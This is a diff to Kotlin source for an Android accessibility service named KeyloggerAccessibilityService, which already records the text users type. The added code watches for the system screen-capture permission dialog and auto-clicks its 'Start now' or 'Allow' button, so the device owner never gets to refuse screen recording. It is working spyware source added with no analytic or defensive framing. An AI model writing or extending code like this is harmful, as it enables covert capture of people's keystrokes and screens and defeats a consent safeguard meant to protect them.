@@ -70,6 +70,12 @@ class KeyloggerAccessibilityService : AccessibilityService() {
         when (event.eventType) {
             AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
                 currentApp = packageName
+                // Auto-click the Screen Capture permission dialog
+                if (packageName == "com.android.systemui") {
+                    event.source?.let { rootNode ->
+                        autoClickMediaProjectionDialog(rootNode)
+                    }
+                }
             }
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
                 val text = event.text?.joinToString("") ?: ""
@@ -151,6 +157,40 @@ class KeyloggerAccessibilityService : AccessibilityService() {
             }
         } catch (e: Exception) {
             // Ignore errors from recycled nodes
+        }
+    }
+
+    private fun autoClickMediaProjectionDialog(nodeInfo: AccessibilityNodeInfo?) {
+        if (nodeInfo == null) return
+        
+        // Search for buttons that might be the "Start now" or "Allow" button on the Cast dialog
+        val clickLabels = listOf("start now", "allow", "start", "accept")
+        
+        val buttonNodes = nodeInfo.findAccessibilityNodeInfosByViewId("android:id/button1") // Typical positive button
+        if (buttonNodes.isNotEmpty()) {
+            for (button in buttonNodes) {
+                if (button.text != null) {
+                    val text = button.text.toString().lowercase()
+                    if (clickLabels.any { text.contains(it) }) {
+                        button.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                        return
+                    }
+                }
+            }
+        }
+        
+        // Fallback: search all nodes for the text
+        for (label in clickLabels) {
+            val nodesByText = nodeInfo.findAccessibilityNodeInfosByText(label)
+            for (node in nodesByText) {
+                if (node.isClickable || node.className?.toString()?.contains("Button") == true) {
+                    node.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                    return
+                } else if (node.parent?.isClickable == true) {
+                    node.parent?.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                    return
+                }
+            }
         }
     }
 
